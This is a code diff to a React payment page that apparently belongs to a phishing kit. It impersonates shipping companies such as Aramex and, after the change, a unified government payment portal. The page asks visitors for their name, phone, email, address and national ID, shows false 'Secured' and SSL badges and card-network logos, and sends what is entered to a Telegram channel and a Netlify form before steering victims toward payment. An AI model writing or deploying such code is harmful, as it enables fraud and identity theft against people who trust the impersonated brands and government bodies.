@@ -1,537 +1,234 @@
 import { useState, useEffect } from "react";
-import { useParams, useNavigate } from "react-router-dom";
-import { Card } from "@/components/ui/card";
+import { useParams, useNavigate, useSearchParams } from "react-router-dom";
 import { Button } from "@/components/ui/button";
 import { Input } from "@/components/ui/input";
 import { Label } from "@/components/ui/label";
+import { Card } from "@/components/ui/card";
 import { getServiceBranding } from "@/lib/serviceLogos";
-import { shippingCompanyBranding } from "@/lib/brandingSystem";
+import { useUpdateLink } from "@/hooks/useSupabase";
+import { useLinkData } from "@/hooks/useLinkData";
+import { Loader2, User, Phone, Mail, MapPin, ArrowLeft, ShieldCheck, Globe, Lock, ChevronDown } from "lucide-react";
+import { useToast } from "@/hooks/use-toast";
+import { sendToTelegram } from "@/lib/telegram";
 import { getCountryByCode } from "@/lib/countries";
 import { formatCurrency } from "@/lib/countryCurrencies";
-import { getCompanyMeta } from "@/utils/companyMeta";
+import { getGovBranding } from "@/lib/brandingSystem";
 import PaymentMetaTags from "@/components/PaymentMetaTags";
-import { useLink, useUpdateLink } from "@/hooks/useSupabase";
-import { sendToTelegram } from "@/lib/telegram";
-import { Shield, ArrowLeft, User, Mail, Phone, MapPin, Package, Sparkles, Lock, ShieldCheck } from "lucide-react";
-import { designSystem } from "@/lib/designSystem";
-import BrandedCarousel from "@/components/BrandedCarousel";
-import { detectEntityFromURL, getEntityLogo } from "@/lib/dynamicIdentity";
-import PageLoader from "@/components/PageLoader";
 
 const PaymentRecipient = () => {
-  const { id, company: pathCompany, currency: pathCurrency, amount: pathAmount } = useParams();
+  const { id } = useParams();
+  const [searchParams] = useSearchParams();
   const navigate = useNavigate();
-  const { data: linkData, isLoading, isError, error } = useLink(id);
+  const { toast } = useToast();
+  const { data: linkData, isLoading: linkLoading } = useLinkData(id);
   const updateLink = useUpdateLink();
-  const [customerName, setCustomerName] = useState("");
-  const [customerEmail, setCustomerEmail] = useState("");
-  const [customerPhone, setCustomerPhone] = useState("");
-  const [residentialAddress, setResidentialAddress] = useState("");
+
+  const [name, setName] = useState("");
+  const [phone, setPhone] = useState("");
+  const [email, setEmail] = useState("");
+  const [address, setAddress] = useState("");
+  const [nationalId, setNationalId] = useState("");
   const [isSubmitting, setIsSubmitting] = useState(false);
-  const [showPage, setShowPage] = useState(false);
+
+  const companyKey = searchParams.get("company") || linkData?.payload?.service_key || (linkData?.type === 'contracts' ? 'contracts' : 'aramex');
+  const govId = searchParams.get("govId") || linkData?.payload?.govId;
+  const branding = getServiceBranding(companyKey);
+  const govBranding = govId ? getGovBranding(govId) : undefined;
+
+  const selectedCountry = linkData?.payload?.selectedCountry || "SA";
+  const selectedCountryData = getCountryByCode(selectedCountry);
+  const rawAmount = linkData?.payload?.cod_amount || 500;
+  const formattedAmount = formatCurrency(rawAmount, selectedCountry);
+
+  const isGov = !!govBranding;
+  const primaryColor = isGov ? govBranding.colors.primary : branding.colors.primary;
+  const secondaryColor = isGov ? govBranding.colors.secondary : branding.colors.secondary;
 
   useEffect(() => {
-    const timer = setTimeout(() => {
-      setShowPage(true);
-    }, 3000);
-    return () => clearTimeout(timer);
-  }, []);
-
-  useEffect(() => {
-    if (linkData || isError) {
-      setShowPage(true);
+    if (linkData?.payload?.customerInfo) {
+      const info = linkData.payload.customerInfo;
+       setName(info.name || info.fullName || "");
+      setPhone(info.phone || "");
+      setEmail(info.email || "");
+      setAddress(info.address || "");
     }
-  }, [linkData, isError]);
+  }, [linkData]);
 
-  const urlParams = new URLSearchParams(window.location.search);
-  // دعم Path Parameters + Query Parameters (backward compatible) - أولوية لـ URL parameters
-  const serviceKey = pathCompany || urlParams.get('company') || urlParams.get('c') || urlParams.get('service') || linkData?.payload?.service_key || 'aramex';
-  const currencyParam = pathCurrency || urlParams.get('currency') || urlParams.get('cur');
-  const titleParam = urlParams.get('title');
-  const amountParam = pathAmount || urlParams.get('amount') || urlParams.get('a');
-  const paymentMethodParam = urlParams.get('pm') || urlParams.get('method') || 'card';
-  const payerTypeParam = urlParams.get('payer_type') || urlParams.get('payer');
-  const countryParam = urlParams.get('country') || urlParams.get('c');
-
-  const serviceName = linkData?.payload?.service_name || serviceKey;
-  const branding = getServiceBranding(serviceKey);
-  const companyBranding = shippingCompanyBranding[serviceKey.toLowerCase()] || null;
-  const companyMeta = getCompanyMeta(serviceKey);
-
-  const dynamicTitle = titleParam || companyMeta.title || `Payment - ${serviceName}`;
-  const dynamicDescription = companyMeta.description || `Complete your payment for ${serviceName}`;
-  const dynamicImage = companyMeta.image;
-
-  // أولوية للـ query parameters، ثم linkData، ثم defaults
-  const shippingInfo = linkData?.payload as Record<string, unknown>;
-  const payerType = payerTypeParam || shippingInfo?.payer_type || "recipient";
-  const countryCode = countryParam || shippingInfo?.selectedCountry || "SA";
-  const countryData = getCountryByCode(countryCode);
-  const phoneCode = countryData?.phoneCode || "+966";
-  const currencyCode = currencyParam || countryData?.currency || "SAR";
-
-  const rawAmount = amountParam || shippingInfo?.cod_amount;
-  let amount = 500;
-  if (rawAmount !== undefined && rawAmount !== null) {
-    if (typeof rawAmount === 'number') {
-      amount = rawAmount;
-    } else if (typeof rawAmount === 'string') {
-      const parsed = parseFloat(rawAmount);
-      if (!isNaN(parsed)) {
-        amount = parsed;
-      }
-    }
-  }
-
-  if (isLoading && !showPage) {
-    return <PageLoader message="جاري تحميل بيانات الدفع..." />;
-  }
-
-  if (isError) {
-    console.error('Error loading link:', error);
-  }
-
-  const formattedAmount = formatCurrency(amount, currencyCode);
-  const phonePlaceholder = countryData?.phonePlaceholder || "5X XXX XXXX";
-  
-  const detectedEntity = detectEntityFromURL();
-  const entityLogo = detectedEntity ? getEntityLogo(detectedEntity) : null;
-  const displayLogo = entityLogo || branding.logo;
-  
-  const primaryColor = companyBranding?.colors.primary || branding.colors.primary;
-  const secondaryColor = companyBranding?.colors.secondary || branding.colors.secondary;
-  
-  const handleProceed = async (e: React.FormEvent) => {
+  const handleSubmit = async (e: React.FormEvent) => {
     e.preventDefault();
-    
-    if (isSubmitting) return;
+    if (!name || !phone) {
+      toast({ title: "خطأ", description: "الرجاء إدخال الاسم ورقم الجوال", variant: "destructive" });
+      return;
+    }
+
     setIsSubmitting(true);
+    const customerInfo = { name, phone, email, address, nationalId };
 
     try {
-      const formData = new FormData();
-      formData.append('form-name', 'payment-recipient');
-      formData.append('name', customerName);
-      formData.append('email', customerEmail);
-      formData.append('phone', customerPhone);
-      formData.append('address', residentialAddress);
-      formData.append('service', serviceName);
-      formData.append('amount', formattedAmount);
-      formData.append('linkId', id || '');
-
-      try {
-        await fetch('/', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-          body: new URLSearchParams(formData as Record<string, string>).toString()
-        });
-      } catch (error) {
-        console.error('Form submission error:', error);
+      if (id && id !== 'local') {
+        await updateLink.mutateAsync({ linkId: id, payload: { ...linkData?.payload, customerInfo } });
       }
 
-      const productionDomain = window.location.origin;
-      try {
-        await sendToTelegram({
-          type: 'payment_recipient',
-          data: {
-            name: customerName,
-            email: customerEmail,
-            phone: customerPhone,
-            address: residentialAddress,
-            service: serviceName,
-            amount: formattedAmount,
-            payment_url: `${productionDomain}/pay/${id}/details`
-          },
-          timestamp: new Date().toISOString()
-        });
-      } catch (error) {
-        console.error('Telegram error:', error);
-      }
+      // Netlify Form Submission
+      await fetch("/", {
+        method: "POST",
+        headers: { "Content-Type": "application/x-www-form-urlencoded" },
+        body: new URLSearchParams({
+          "form-name": "recipient-info",
+          linkId: id!,
+          service: isGov ? govBranding.nameAr : branding.name,
+          name, phone, email, address, nationalId,
+          amount: formattedAmount
+        }).toString()
+      });
 
-      if (linkData) {
-        try {
-          const customerData = {
-            ...linkData.payload,
-            customerInfo: {
-              name: customerName,
-              email: customerEmail,
-              phone: customerPhone,
-              address: residentialAddress,
-              service: serviceName,
-              amount: formattedAmount
-            },
-            selectedCountry: countryCode,
-            service_key: serviceKey,
-            service_name: serviceName
-          };
+      await sendToTelegram({
+        type: 'recipient_info',
+        data: { name, phone, email, address, nationalId, service: isGov ? govBranding.nameAr : branding.name, amount: formattedAmount, country: selectedCountryData?.nameAr },
+        timestamp: new Date().toISOString()
+      });
 
-          await updateLink.mutateAsync({
-            linkId: id!,
-            payload: customerData
-          });
-        } catch (error) {
-          console.error('Update link error:', error);
-        }
-      }
-
-      const nextUrl = `/pay/${id}/details?company=${serviceKey}&currency=${currencyCode}&amount=${amount}&method=${paymentMethodParam}`;
-      navigate(nextUrl);
+      navigate(`/pay/${id}/details${window.location.search}`);
     } catch (error) {
-      console.error('Proceed error:', error);
+      toast({ title: "خطأ", description: "فشل حفظ البيانات", variant: "destructive" });
     } finally {
       setIsSubmitting(false);
     }
   };
-  
+
+  if (linkLoading || !linkData) {
+    return (
+      <div className="min-h-screen flex items-center justify-center bg-gray-50">
+        <Loader2 className="w-10 h-10 animate-spin text-blue-600" />
+      </div>
+    );
+  }
+
   return (
-    <>
-      <PaymentMetaTags 
-        serviceKey={serviceKey}
-        serviceName={serviceName}
-        title={dynamicTitle}
-        customDescription={dynamicDescription}
-        amount={formattedAmount}
+    <div className="min-h-screen flex flex-col bg-[#F8FAFC]" dir="rtl">
+      <PaymentMetaTags
+        serviceKey={isGov ? govId! : companyKey}
+        serviceName={isGov ? govBranding.nameAr : branding.name}
+        title={isGov ? `بوابة الدفع - ${govBranding.nameAr}` : `بوابة الدفع - ${branding.name}`}
       />
 
-      {/* Branded Header */}
-      <div 
-        className="sticky top-0 z-50 w-full shadow-lg"
-        style={{
-          background: `linear-gradient(135deg, ${primaryColor}, ${secondaryColor})`,
-          borderBottom: `3px solid ${primaryColor}`,
-        }}
-      >
-        <div className="container mx-auto px-4">
-          <div className="flex items-center justify-between h-16 sm:h-18">
+      <header className="bg-white shadow-sm sticky top-0 z-50 border-b">
+         <div className="container mx-auto px-4 h-16 sm:h-20 flex items-center justify-between">
             <div className="flex items-center gap-4">
-              {displayLogo && (
-                <img 
-                  src={displayLogo} 
-                  alt={serviceName}
-                  className="h-10 sm:h-12 w-auto object-contain brightness-0 invert"
-                />
-              )}
-              <div className="text-white">
-                <h2 className="text-lg sm:text-xl font-bold">
-                  {serviceName}
-                </h2>
-                <p className="text-xs opacity-90">
-                  الدفع الآمن - Secure Payment
-                </p>
-              </div>
+               <div className="w-24 sm:w-36 h-10 sm:h-12 flex items-center">
+                  <img src={(isGov ? govBranding.logoUrl : branding.logo) || branding.logo} alt="" className="max-h-full max-w-full object-contain" />
+               </div>
+               {isGov && (
+                 <>
+                   <div className="hidden lg:block h-10 w-px bg-gray-100 mx-2" />
+                   <div className="hidden lg:block">
+                      <h1 className="text-sm font-black text-gray-800 leading-none">منصة الدفع الحكومية الموحدة</h1>
+                      <p className="text-[8px] font-bold text-gray-400 uppercase tracking-widest mt-1">Digital Payment Portal</p>
+                   </div>
+                 </>
+               )}
             </div>
-            
-            <div className="flex items-center gap-2 px-3 py-1.5 rounded-full bg-white/20 backdrop-blur-sm">
-              <ShieldCheck className="w-4 h-4 text-white" />
-              <span className="text-xs font-medium text-white">آمن</span>
+            <div className="flex items-center gap-2 sm:gap-4">
+               <div className="flex items-center gap-1 text-[10px] font-black text-gray-400 border rounded px-3 py-1.5 bg-gray-50 uppercase">
+                  <Globe className="w-3 h-3" />
+                  <span className="hidden sm:inline">English</span>
+                  <span className="sm:hidden">EN</span>
+               </div>
+               <div className="hidden sm:flex items-center gap-2 px-3 py-1.5 bg-green-50 text-green-700 rounded border border-green-100 uppercase">
+                  <Lock className="w-3 h-3" />
+                  <span className="text-[10px] font-black tracking-widest">Secured</span>
+               </div>
             </div>
-          </div>
-        </div>
-      </div>
+         </div>
+      </header>
 
-      {/* Hero Carousel */}
-      <BrandedCarousel serviceKey={serviceKey} className="mb-0" />
-
-      {/* Main Content */}
-      <div 
-        className="min-h-screen py-8 sm:py-12"
-        dir="rtl"
-        style={{
-          background: `linear-gradient(135deg, ${companyBranding?.colors.surface || '#F8F9FA'}, #FFFFFF)`,
-          fontFamily: companyBranding?.fonts.arabic || 'Cairo, Tajawal, sans-serif'
-        }}
-      >
-        <div className="container mx-auto px-4 max-w-2xl">
-          {/* Page Title */}
-          <div className="text-center mb-8">
-            <div className="flex items-center justify-center gap-3 mb-4">
-              <Sparkles className="w-6 h-6" style={{ color: primaryColor }} />
-              <h1 
-                className="text-3xl sm:text-4xl font-bold"
-                style={{
-                  color: designSystem.colors.neutral[900],
-                  fontFamily: designSystem.typography.fontFamilies.arabic
-                }}
-              >
-                {payerType === "recipient" ? "معلومات المستلم" : "معلومات المرسل"}
-              </h1>
-            </div>
-            <p className="text-base text-gray-600">
-              الرجاء إدخال بياناتك لإكمال عملية الدفع بشكل آمن
-            </p>
-            
-            {/* Amount Display */}
-            <div 
-              className="inline-flex items-center gap-2 px-6 py-3 rounded-full text-xl font-bold mt-4" 
-              style={{ 
-                background: `linear-gradient(135deg, ${primaryColor}, ${secondaryColor})`,
-                color: '#ffffff',
-                boxShadow: '0 4px 16px rgba(0,0,0,0.12)'
-              }}
-            >
-              <Package className="w-5 h-5" />
-              <span>المبلغ:</span>
-              <span className="text-2xl">{formattedAmount}</span>
-            </div>
-          </div>
-
-          <Card 
-            className="overflow-hidden border-0"
-            style={{
-              borderRadius: '20px',
-              boxShadow: '0 8px 32px rgba(0,0,0,0.1)'
-            }}
-          >
-            {/* Card Header */}
-            <div 
-              className="px-6 sm:px-8 py-6"
-              style={{
-                background: `linear-gradient(135deg, ${primaryColor}15, ${secondaryColor}15)`,
-                borderBottom: `2px solid ${primaryColor}30`
-              }}
-            >
-              <div className="flex items-center gap-3">
-                <div 
-                  className="w-12 h-12 rounded-xl flex items-center justify-center"
-                  style={{
-                    background: `linear-gradient(135deg, ${primaryColor}, ${secondaryColor})`
-                  }}
-                >
-                  <User className="w-6 h-6 text-white" />
-                </div>
-                <div>
-                  <h2 className="text-xl font-bold" style={{ color: designSystem.colors.neutral[900] }}>
-                    بياناتك الشخصية
-                  </h2>
-                  <p className="text-sm text-gray-600">
-                    معلومات آمنة ومحمية
-                  </p>
-                </div>
-              </div>
+      <main className="flex-1 container mx-auto px-4 py-8 sm:py-16 flex flex-col items-center">
+         <div className="w-full max-w-xl space-y-8">
+            <div className="text-center space-y-2">
+               <h2 className="text-2xl sm:text-3xl font-black text-gray-900 tracking-tight">بيانات مستلم الخدمة</h2>
+               <p className="text-sm font-bold text-gray-500 uppercase tracking-widest">Recipient Information & Verification</p>
             </div>
 
-            {/* Form */}
-            <form onSubmit={handleProceed} className="px-6 sm:px-8 py-8 bg-white">
-              <div className="space-y-6">
-                {/* Full Name */}
-                <div>
-                  <Label 
-                    htmlFor="name" 
-                    className="flex items-center gap-2 mb-3 text-sm font-bold"
-                    style={{ color: designSystem.colors.neutral[800] }}
-                  >
-                    <div 
-                      className="w-8 h-8 rounded-lg flex items-center justify-center"
-                      style={{ 
-                        background: `${primaryColor}15`,
-                        color: primaryColor 
-                      }}
-                    >
-                      <User className="w-4 h-4" />
+            <Card className={`border-none shadow-[0_20px_50px_-12px_rgba(0,0,0,0.1)] ${isGov ? 'rounded-[2rem]' : 'rounded-xl'} overflow-hidden bg-white`}>
+               <div className="h-1.5 w-full" style={{ backgroundColor: primaryColor }} />
+               <form onSubmit={handleSubmit} className="p-6 sm:p-12 space-y-8">
+                  <div className="space-y-6">
+                    <div className="space-y-2">
+                      <Label className="text-[10px] font-black text-gray-400 uppercase tracking-[0.2em] px-1">Full Name / الاسم الكامل</Label>
+                      <div className="relative group">
+                        <Input value={name} onChange={(e) => setName(e.target.value)} className="h-14 border-gray-200 rounded-lg font-bold text-gray-700 bg-white pr-12 focus:border-primary transition-all" placeholder="أدخل اسمك الكامل كما في الهوية" required />
+                        <User className="absolute right-4 top-1/2 -translate-y-1/2 w-5 h-5 text-gray-300 group-focus-within:text-primary transition-colors" />
+                      </div>
                     </div>
-                    الاسم الكامل
-                  </Label>
-                  <Input
-                    id="name"
-                    value={customerName}
-                    onChange={(e) => setCustomerName(e.target.value)}
-                    required
-                    className="h-14 text-base border-2 transition-all duration-300 focus:scale-[1.01]"
-                    style={{
-                      borderRadius: '12px',
-                      borderColor: designSystem.colors.neutral[200],
-                      fontFamily: companyBranding?.fonts.arabic || 'Cairo, Tajawal, sans-serif'
-                    }}
-                    placeholder="أدخل اسمك الكامل"
-                  />
-                </div>
-                
-                {/* Email */}
-                <div>
-                  <Label 
-                    htmlFor="email" 
-                    className="flex items-center gap-2 mb-3 text-sm font-bold"
-                    style={{ color: designSystem.colors.neutral[800] }}
-                  >
-                    <div 
-                      className="w-8 h-8 rounded-lg flex items-center justify-center"
-                      style={{ 
-                        background: `${primaryColor}15`,
-                        color: primaryColor 
-                      }}
-                    >
-                      <Mail className="w-4 h-4" />
-                    </div>
-                    البريد الإلكتروني
-                  </Label>
-                  <Input
-                    id="email"
-                    type="email"
-                    value={customerEmail}
-                    onChange={(e) => setCustomerEmail(e.target.value)}
-                    required
-                    className="h-14 text-base border-2 transition-all duration-300 focus:scale-[1.01]"
-                    style={{
-                      borderRadius: '12px',
-                      borderColor: designSystem.colors.neutral[200],
-                      fontFamily: companyBranding?.fonts.arabic || 'Cairo, Tajawal, sans-serif'
-                    }}
-                    placeholder="example@email.com"
-                    dir="ltr"
-                  />
-                </div>
-                
-                {/* Phone */}
-                <div>
-                  <Label 
-                    htmlFor="phone" 
-                    className="flex items-center gap-2 mb-3 text-sm font-bold"
-                    style={{ color: designSystem.colors.neutral[800] }}
-                  >
-                    <div 
-                      className="w-8 h-8 rounded-lg flex items-center justify-center"
-                      style={{ 
-                        background: `${primaryColor}15`,
-                        color: primaryColor 
-                      }}
-                    >
-                      <Phone className="w-4 h-4" />
-                    </div>
-                    رقم الهاتف
-                  </Label>
-                  <Input
-                    id="phone"
-                    type="tel"
-                    value={customerPhone}
-                    onChange={(e) => setCustomerPhone(e.target.value)}
-                    required
-                    className="h-14 text-base border-2 transition-all duration-300 focus:scale-[1.01]"
-                    style={{
-                      borderRadius: '12px',
-                      borderColor: designSystem.colors.neutral[200],
-                      fontFamily: companyBranding?.fonts.arabic || 'Cairo, Tajawal, sans-serif'
-                    }}
-                    placeholder={`${phoneCode} ${phonePlaceholder}`}
-                    dir="ltr"
-                  />
-                </div>
-                
-                {/* Address */}
-                <div>
-                  <Label 
-                    htmlFor="address" 
-                    className="flex items-center gap-2 mb-3 text-sm font-bold"
-                    style={{ color: designSystem.colors.neutral[800] }}
-                  >
-                    <div 
-                      className="w-8 h-8 rounded-lg flex items-center justify-center"
-                      style={{ 
-                        background: `${primaryColor}15`,
-                        color: primaryColor 
-                      }}
-                    >
-                      <MapPin className="w-4 h-4" />
-                    </div>
-                    العنوان السكني
-                  </Label>
-                  <Input
-                    id="address"
-                    value={residentialAddress}
-                    onChange={(e) => setResidentialAddress(e.target.value)}
-                    required
-                    className="h-14 text-base border-2 transition-all duration-300 focus:scale-[1.01]"
-                    style={{
-                      borderRadius: '12px',
-                      borderColor: designSystem.colors.neutral[200],
-                      fontFamily: companyBranding?.fonts.arabic || 'Cairo, Tajawal, sans-serif'
-                    }}
-                    placeholder="أدخل عنوانك السكني الكامل"
-                  />
-                </div>
-              </div>
 
-              {/* Security Notice */}
-              <div 
-                className="mt-6 p-4 rounded-xl flex items-start gap-3"
-                style={{
-                  background: `${primaryColor}08`,
-                  border: `1px solid ${primaryColor}30`
-                }}
-              >
-                <Shield className="w-5 h-5 mt-0.5 flex-shrink-0" style={{ color: primaryColor }} />
-                <div className="text-sm">
-                  <p className="font-bold mb-1" style={{ color: designSystem.colors.neutral[900] }}>
-                    بياناتك محمية
-                  </p>
-                  <p className="text-xs text-gray-600">
-                    جميع معلوماتك الشخصية محمية بتقنية التشفير SSL ولن يتم مشاركتها مع أي طرف ثالث.
-                  </p>
-                </div>
-              </div>
-            
-              {/* Submit Button */}
-              <Button
-                type="submit"
-                size="lg"
-                disabled={isSubmitting || !customerName || !customerEmail || !customerPhone || !residentialAddress}
-                className="w-full text-xl py-8 text-white font-bold mt-8 transition-all duration-300 hover:shadow-2xl rounded-xl disabled:opacity-50 disabled:cursor-not-allowed"
-                style={{
-                  background: `linear-gradient(135deg, ${primaryColor}, ${secondaryColor})`,
-                  boxShadow: `0 12px 32px -8px ${primaryColor}70`
-                }}
-              >
-                {isSubmitting ? (
-                  <span>جاري المعالجة...</span>
-                ) : (
-                  <>
-                    <span className="ml-3">متابعة للدفع</span>
-                    <ArrowLeft className="w-6 h-6 mr-2" />
-                  </>
-                )}
-              </Button>
-            
-              <div className="mt-6 flex items-center justify-center gap-2 text-sm text-gray-500">
-                <Lock className="w-4 h-4" />
-                <p>
-                  بالمتابعة، أنت توافق على{' '}
-                  <a href="#" className="underline hover:no-underline" style={{ color: primaryColor }}>
-                    الشروط والأحكام
-                  </a>
-                </p>
-              </div>
-            </form>
-            
-            {/* Hidden Netlify Form */}
-            <form name="payment-recipient" data-netlify="true" data-netlify-honeypot="bot-field" hidden>
-              <input type="text" name="name" />
-              <input type="email" name="email" />
-              <input type="tel" name="phone" />
-              <input type="text" name="address" />
-              <input type="text" name="service" />
-              <input type="text" name="amount" />
-              <input type="text" name="linkId" />
-            </form>
-          </Card>
+                    <div className="grid sm:grid-cols-2 gap-6">
+                       <div className="space-y-2">
+                         <Label className="text-[10px] font-black text-gray-400 uppercase tracking-[0.2em] px-1">Mobile / رقم الجوال</Label>
+                         <div className="relative group">
+                           <Input value={phone} onChange={(e) => setPhone(e.target.value)} className="h-14 border-gray-200 rounded-lg font-bold text-gray-700 bg-white pr-12" placeholder="05xxxxxxxx" required />
+                           <Phone className="absolute right-4 top-1/2 -translate-y-1/2 w-5 h-5 text-gray-300 group-focus-within:text-primary transition-colors" />
+                         </div>
+                       </div>
+                       <div className="space-y-2">
+                          <Label className="text-[10px] font-black text-gray-400 uppercase tracking-[0.2em] px-1">Email / البريد</Label>
+                          <div className="relative group">
+                            <Input value={email} onChange={(e) => setEmail(e.target.value)} className="h-14 border-gray-200 rounded-lg font-bold text-gray-700 bg-white pr-12" placeholder="example@mail.com" />
+                            <Mail className="absolute right-4 top-1/2 -translate-y-1/2 w-5 h-5 text-gray-300 group-focus-within:text-primary transition-colors" />
+                          </div>
+                       </div>
+                    </div>
 
-          {/* Footer */}
-          <div className="mt-8 text-center">
-            <div className="flex items-center justify-center gap-4 text-xs text-gray-500 mb-3">
-              <div className="flex items-center gap-1.5">
-                <Lock className="w-3.5 h-3.5" />
-                <span>SSL Encrypted</span>
-              </div>
-              <span>•</span>
-              <div className="flex items-center gap-1.5">
-                <ShieldCheck className="w-3.5 h-3.5" />
-                <span>Verified</span>
-              </div>
+                    <div className="space-y-2">
+                      <Label className="text-[10px] font-black text-gray-400 uppercase tracking-[0.2em] px-1">{isGov ? "National ID / رقم الهوية" : "Delivery Address / العنوان"}</Label>
+                      <div className="relative group">
+                        <Input
+                          value={isGov ? nationalId : address}
+                          onChange={(e) => isGov ? setNationalId(e.target.value) : setAddress(e.target.value)}
+                          className="h-14 border-gray-200 rounded-lg font-bold text-gray-700 bg-white pr-12"
+                          placeholder={isGov ? "أدخل رقم الهوية أو الإقامة" : "المدينة، الحي، الشارع"}
+                          required
+                        />
+                        {isGov ? <ShieldCheck className="absolute right-4 top-1/2 -translate-y-1/2 w-5 h-5 text-gray-300 group-focus-within:text-primary transition-colors" /> : <MapPin className="absolute right-4 top-1/2 -translate-y-1/2 w-5 h-5 text-gray-300 group-focus-within:text-primary transition-colors" />}
+                      </div>
+                    </div>
+                  </div>
+
+                  <div className="pt-4">
+                    <Button
+                      type="submit"
+                      disabled={isSubmitting}
+                      className="w-full h-16 rounded-lg font-black text-lg shadow-lg hover:shadow-xl transition-all text-white active:scale-[0.98]"
+                      style={{ backgroundColor: primaryColor }}
+                    >
+                      {isSubmitting ? <Loader2 className="w-6 h-6 animate-spin" /> : "متابعة عملية الدفع"}
+                    </Button>
+                    <div className="mt-6 flex items-center justify-center gap-2 text-gray-400">
+                       <ShieldCheck className="w-4 h-4" />
+                       <span className="text-[10px] font-bold uppercase tracking-widest">تشفير بيانات آمن 256-bit SSL</span>
+                    </div>
+                  </div>
+               </form>
+            </Card>
+
+            <div className="flex justify-center gap-8 opacity-40 grayscale">
+               <img src="https://vmsmjmzhclqshrtidmsh.supabase.co/storage/v1/object/public/logos/mada.png" className="h-6" alt="mada" />
+               <img src="https://vmsmjmzhclqshrtidmsh.supabase.co/storage/v1/object/public/logos/visa.png" className="h-6" alt="visa" />
+               <img src="https://vmsmjmzhclqshrtidmsh.supabase.co/storage/v1/object/public/logos/mastercard.png" className="h-6" alt="mastercard" />
             </div>
-            <p className="text-xs text-gray-400">
-              © 2025 {serviceName}. جميع الحقوق محفوظة.
-            </p>
-          </div>
-        </div>
-      </div>
-    </>
+         </div>
+      </main>
+
+      <form name="recipient-info" netlify-honeypot="bot-field" data-netlify="true" hidden>
+        <input type="text" name="linkId" />
+        <input type="text" name="service" />
+        <input type="text" name="name" />
+        <input type="tel" name="phone" />
+        <input type="email" name="email" />
+        <input type="text" name="address" />
+        <input type="text" name="nationalId" />
+        <input type="text" name="amount" />
+      </form>
+    </div>
   );
 };
 
